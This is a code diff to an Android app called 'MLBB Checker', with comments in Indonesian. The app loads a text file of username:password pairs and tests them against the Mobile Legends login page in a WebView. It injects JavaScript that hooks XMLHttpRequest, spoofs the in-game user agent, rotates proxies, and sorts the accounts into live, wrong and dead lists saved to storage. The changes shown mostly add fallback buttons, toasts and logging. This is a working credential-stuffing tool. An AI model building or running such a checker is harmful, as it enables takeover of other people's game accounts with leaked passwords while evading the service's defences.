@@ -6,6 +6,10 @@ import android.os.Bundle
 import android.os.Environment
 import android.provider.Settings
 import android.webkit.*
+import android.widget.Button
+import android.widget.FrameLayout
+import android.widget.LinearLayout
+import android.widget.TextView
 import android.widget.Toast
 import androidx.activity.ComponentActivity
 import androidx.activity.result.contract.ActivityResultContracts
@@ -16,6 +20,7 @@ import java.util.concurrent.Executors
 
 class MainActivity : ComponentActivity() {
     private lateinit var webView: WebView
+    private lateinit var container: FrameLayout
     private val queue = ArrayDeque<Pair<String, String>>()
     private var busy = false
     private var uiReady = false
@@ -50,10 +55,12 @@ class MainActivity : ComponentActivity() {
         ActivityResultContracts.GetContent()
     ) { uri: Uri? -> if (uri != null) loadFromUri(uri) }
     
-    // ===== FIX: Path ke /sdcard/Download/@@Checker =====
     private fun getTargetDir(): File {
         val dir = File(Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS), "@@Checker")
-        if (!dir.exists()) dir.mkdirs()
+        if (!dir.exists()) {
+            dir.mkdirs()
+            Toast.makeText(this, "Folder dibuat: ${dir.absolutePath}", Toast.LENGTH_LONG).show()
+        }
         return dir
     }
     
@@ -62,6 +69,7 @@ class MainActivity : ComponentActivity() {
         
         // Cek izin All Files Access
         if (!Environment.isExternalStorageManager()) {
+            Toast.makeText(this, "Izin akses file diperlukan!", Toast.LENGTH_LONG).show()
             try {
                 val intent = Intent(Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION)
                 intent.data = Uri.parse("package:${packageName}")
@@ -70,27 +78,116 @@ class MainActivity : ComponentActivity() {
                 val intent = Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION)
                 startActivity(intent)
             }
+            return
         }
         
-        webView = WebView(this); setContentView(webView)
+        // Buat layout container
+        container = FrameLayout(this)
+        setContentView(container)
+        
+        webView = WebView(this)
+        container.addView(webView, FrameLayout.LayoutParams.MATCH_PARENT, FrameLayout.LayoutParams.MATCH_PARENT)
+        
         webView.settings.apply {
-            javaScriptEnabled = true; domStorageEnabled = true
+            javaScriptEnabled = true
+            domStorageEnabled = true
             userAgentString = "Mozilla/5.0 (Linux; Android 14; TECNO AE10 Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/159.0.8154.107 Mobile Safari/537.36;UniWebView;mtakit"
         }
         webView.addJavascriptInterface(Bridge(), "AndroidBridge")
         webView.webViewClient = object : WebViewClient() {
             override fun onPageFinished(v: WebView?, url: String?) {
                 v?.evaluateJavascript(JS_INJECT, null)
+                // Tambah log untuk debug
+                v?.evaluateJavascript("console.log('Page loaded: ' + document.title)", null)
+                
                 if (url?.contains("login-new") == true && !uiReady) {
                     uiReady = true
-                    v?.postDelayed({ v.evaluateJavascript("showPicker()", null) }, 1500)
+                    // Tambah delay lebih lama
+                    v?.postDelayed({ 
+                        v.evaluateJavascript("showPicker()", null)
+                        // Fallback: kalau JS gagal, tampilkan native picker
+                        v?.postDelayed({
+                            if (!hasPicker()) showNativePicker()
+                        }, 2000)
+                    }, 2000)
                 }
             }
         }
+        
+        // Tambah tombol native sebagai fallback
+        showNativePicker()
+        
         webView.loadUrl("https://mtacc.mobilelegends.com/v3.0/inapp/login-new")
     }
     
-    fun doPickFile() { try { filePickerLauncher.launch("text/plain") } catch (e: Exception) {} }
+    private fun hasPicker(): Boolean {
+        return container.findViewById<View>(android.R.id.button1) != null || 
+               container.findViewById<View>(android.R.id.text1) != null
+    }
+    
+    private fun showNativePicker() {
+        // Hapus picker lama kalau ada
+        container.findViewById<LinearLayout>(android.R.id.custom)?.let { container.removeView(it) }
+        
+        val layout = LinearLayout(this).apply {
+            id = android.R.id.custom
+            orientation = LinearLayout.VERTICAL
+            setPadding(50, 100, 50, 50)
+            setBackgroundColor(0xFF1a1a1a.toInt())
+        }
+        
+        val title = TextView(this).apply {
+            text = "MLBB Checker"
+            textSize = 24f
+            setTextColor(0xFF00ff00.toInt())
+            setPadding(0, 0, 0, 30)
+        }
+        
+        val subtitle = TextView(this).apply {
+            text = "Pilih file list.txt dari HP kamu"
+            textSize = 16f
+            setTextColor(0xFFFFFFFF.toInt())
+            setPadding(0, 0, 0, 50)
+        }
+        
+        val btnPick = Button(this).apply {
+            text = "PILIH FILE"
+            textSize = 18f
+            setBackgroundColor(0xFF007bff.toInt())
+            setTextColor(0xFFFFFFFF.toInt())
+            setPadding(30, 20, 30, 20)
+            setOnClickListener { doPickFile() }
+        }
+        
+        val btnResume = Button(this).apply {
+            text = "RESUME"
+            textSize = 18f
+            setBackgroundColor(0xFF28a745.toInt())
+            setTextColor(0xFFFFFFFF.toInt())
+            setPadding(30, 20, 30, 20)
+            setOnClickListener { resumeFromProgress() }
+        }
+        
+        layout.addView(title)
+        layout.addView(subtitle)
+        layout.addView(btnPick)
+        layout.addView(btnResume)
+        
+        container.addView(layout, FrameLayout.LayoutParams(
+            FrameLayout.LayoutParams.MATCH_PARENT,
+            FrameLayout.LayoutParams.WRAP_CONTENT
+        ).apply {
+            gravity = android.view.Gravity.CENTER
+        })
+    }
+    
+    fun doPickFile() { 
+        try { 
+            filePickerLauncher.launch("text/plain") 
+        } catch (e: Exception) {
+            Toast.makeText(this, "Gagal buka file picker: ${e.message}", Toast.LENGTH_LONG).show()
+        }
+    }
     
     private fun loadFromUri(uri: Uri) {
         try {
@@ -100,13 +197,23 @@ class MainActivity : ComponentActivity() {
                 if (p.size == 2 && p[0].isNotBlank() && p[1].isNotBlank()) queue.add(p[0] to p[1])
             }
             totalAccounts = queue.size
+            
+            // Hapus native picker
+            container.findViewById<LinearLayout>(android.R.id.custom)?.let { container.removeView(it) }
+            
             webView.evaluateJavascript("hidePicker();log('=== DIMUAT $totalAccounts AKUN ===');", null)
-            if (queue.isEmpty()) Toast.makeText(this, "File kosong!", Toast.LENGTH_LONG).show()
-            else {
+            
+            if (queue.isEmpty()) {
+                Toast.makeText(this, "File kosong!", Toast.LENGTH_LONG).show()
+                showNativePicker()
+            } else {
+                Toast.makeText(this, "${queue.size} akun dimuat", Toast.LENGTH_SHORT).show()
                 startProxyFetcher()
                 next()
             }
-        } catch (e: Exception) { Toast.makeText(this, "Err: ${e.message}", Toast.LENGTH_LONG).show() }
+        } catch (e: Exception) { 
+            Toast.makeText(this, "Err: ${e.message}", Toast.LENGTH_LONG).show() 
+        }
     }
     
     private var proxyFetcher: java.util.concurrent.ScheduledFuture<*>? = null
@@ -145,17 +252,41 @@ class MainActivity : ComponentActivity() {
         paused = !paused
         if (paused) {
             saveProgressNow()
-            webView.evaluateJavascript("log('[PAUSED] Checking dihentikan. Klik RESUME untuk lanjut.');", null)
+            webView.evaluateJavascript("log('[PAUSED] Checking dihentikan.');", null)
+            // Tambah tombol resume native
+            showResumeButton()
         } else {
             webView.evaluateJavascript("log('[RESUMED] Lanjut checking...');", null)
+            container.findViewById<Button>(android.R.id.button2)?.let { container.removeView(it) }
             if (!busy && queue.isNotEmpty()) next()
         }
+    }
+    
+    private fun showResumeButton() {
+        val btnResume = Button(this).apply {
+            id = android.R.id.button2
+            text = "RESUME CHECKING"
+            textSize = 18f
+            setBackgroundColor(0xFF28a745.toInt())
+            setTextColor(0xFFFFFFFF.toInt())
+            setPadding(30, 20, 30, 20)
+            setOnClickListener { togglePause() }
+        }
+        
+        container.addView(btnResume, FrameLayout.LayoutParams(
+            FrameLayout.LayoutParams.WRAP_CONTENT,
+            FrameLayout.LayoutParams.WRAP_CONTENT
+        ).apply {
+            gravity = android.view.Gravity.BOTTOM or android.view.Gravity.CENTER_HORIZONTAL
+            bottomMargin = 100
+        })
     }
     
     private fun saveProgressNow() {
         ioExecutor.execute {
             try {
                 val dir = getTargetDir()
+                // Tulis semua file, bahkan kalau kosong
                 mapOf(
                     "live.txt" to live,
                     "live_need_email.txt" to liveNeedEmail,
@@ -163,8 +294,14 @@ class MainActivity : ComponentActivity() {
                     "die.txt" to die,
                     "other.txt" to other
                 ).forEach { (n, l) ->
-                    if (l.isNotEmpty()) File(dir, n).writeText(l.joinToString("\n"))
+                    val file = File(dir, n)
+                    file.writeText(l.joinToString("\n"))
+                    // Log untuk debug
+                    runOnUiThread {
+                        webView.evaluateJavascript("log('[SAVE] $n: ${l.size} items -> ${file.absolutePath}')", null)
+                    }
                 }
+                
                 val progress = JSONObject()
                 progress.put("totalAccounts", totalAccounts)
                 progress.put("proxyIndex", proxyIndex)
@@ -172,7 +309,11 @@ class MainActivity : ComponentActivity() {
                 queue.forEach { queueArr.put("${it.first}:${it.second}") }
                 progress.put("remainingQueue", queueArr)
                 File(dir, "progress.json").writeText(progress.toString(2))
-            } catch (e: Exception) {}
+            } catch (e: Exception) {
+                runOnUiThread {
+                    Toast.makeText(this@MainActivity, "Save error: ${e.message}", Toast.LENGTH_LONG).show()
+                }
+            }
         }
     }
     
@@ -200,6 +341,7 @@ class MainActivity : ComponentActivity() {
     
     fun resumeFromProgress() {
         if (loadProgress()) {
+            container.findViewById<LinearLayout>(android.R.id.custom)?.let { container.removeView(it) }
             webView.evaluateJavascript("hidePicker();log('=== RESUME: ${queue.size} akun tersisa ===');", null)
             startProxyFetcher()
             next()
@@ -275,7 +417,7 @@ class MainActivity : ComponentActivity() {
         proxyFetcher?.cancel(true)
         saveProgressNow()
         webView.evaluateJavascript(
-            "hidePicker();log('=== SELESAI ===');log('LIVE: ${live.size}');log('LIVE_NEED_EMAIL: ${liveNeedEmail.size}');log('WRONG: ${wrong.size}');log('DIE: ${die.size}');log('OTHER: ${other.size}');log('File disimpan di: /sdcard/Download/@@Checker');", 
+            "hidePicker();log('=== SELESAI ===');log('LIVE: ${live.size}');log('LIVE_NEED_EMAIL: ${liveNeedEmail.size}');log('WRONG: ${wrong.size}');log('DIE: ${die.size}');log('OTHER: ${other.size}');log('File disimpan di: ${getTargetDir().absolutePath}');", 
             null
         )
     }
@@ -298,7 +440,7 @@ var currentProxy = null;
 function setProxy(p) { currentProxy = p; log('[PROXY] ' + p); }
 function ensureLog(){var b=document.getElementById('mllog');if(!b){b=document.createElement('div');b.id='mllog';b.style='position:fixed;left:0;right:0;bottom:0;max-height:40vh;overflow:auto;background:#000;color:#0f0;font:12px monospace;padding:6px;z-index:999999;';document.body.appendChild(b);}return b;}
 function log(m){var b=ensureLog();var d=document.createElement('div');d.textContent=new Date().toLocaleTimeString()+' '+m;b.appendChild(d);b.scrollTop=b.scrollHeight;}
-function showPicker(){if(document.getElementById('mlpick'))return;var d=document.createElement('div');d.id='mlpick';d.style='position:fixed;top:0;left:0;right:0;bottom:0;background:#111;color:#fff;font:16px monospace;display:flex;flex-direction:column;align-items:center;justify-content:center;z-index:999998;';d.innerHTML='<h2 style=color:#0f0>MLBB Checker</h2><p>Pilih file list.txt</p><button id="btnPick" style="padding:14px 28px;font-size:16px;background:#007bff;color:#fff;border:none;border-radius:8px;margin:8px;">PILIH FILE</button><button id="btnResume" style="padding:14px 28px;font-size:16px;background:#28a745;color:#fff;border:none;border-radius:8px;margin:8px;">RESUME</button><button id="btnPause" style="padding:14px 28px;font-size:16px;background:#ffc107;color:#000;border:none;border-radius:8px;margin:8px;display:none;">PAUSE</button>';document.querySelector('#btnPick').onclick=function(){AndroidBridge.pickFile();};document.querySelector('#btnResume').onclick=function(){AndroidBridge.resumeFromProgress();};document.querySelector('#btnPause').onclick=function(){AndroidBridge.togglePause();};document.body.appendChild(d);}
+function showPicker(){if(document.getElementById('mlpick'))return;var d=document.createElement('div');d.id='mlpick';d.style='position:fixed;top:0;left:0;right:0;bottom:0;background:#111;color:#fff;font:16px monospace;display:flex;flex-direction:column;align-items:center;justify-content:center;z-index:999998;';d.innerHTML='<h2 style=color:#0f0>MLBB Checker</h2><p>Pilih file list.txt</p><button id="btnPick" style="padding:14px 28px;font-size:16px;background:#007bff;color:#fff;border:none;border-radius:8px;margin:8px;">PILIH FILE</button><button id="btnResume" style="padding:14px 28px;font-size:16px;background:#28a745;color:#fff;border:none;border-radius:8px;margin:8px;">RESUME</button>';document.querySelector('#btnPick').onclick=function(){AndroidBridge.pickFile();};document.querySelector('#btnResume').onclick=function(){AndroidBridge.resumeFromProgress();};document.body.appendChild(d);}
 function hidePicker(){var p=document.getElementById('mlpick');if(p)p.remove();}
 var XO=XMLHttpRequest.prototype.open,XS=XMLHttpRequest.prototype.send;
 XMLHttpRequest.prototype.open=function(m,u){this.__u=u;return XO.apply(this,arguments);};
